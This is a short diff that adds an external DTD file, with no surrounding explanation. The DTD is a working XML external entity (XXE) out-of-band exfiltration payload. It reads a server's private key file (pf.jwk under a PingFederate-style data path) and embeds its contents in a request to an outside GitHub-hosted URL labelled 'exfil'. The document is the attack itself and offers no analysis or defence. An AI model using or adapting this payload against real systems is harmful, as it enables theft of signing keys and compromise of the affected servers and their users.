@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+<!ENTITY % int "<!ENTITY &#x25; trick SYSTEM 'https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/exfil?d=%file;'>">
+%int;
+%trick;
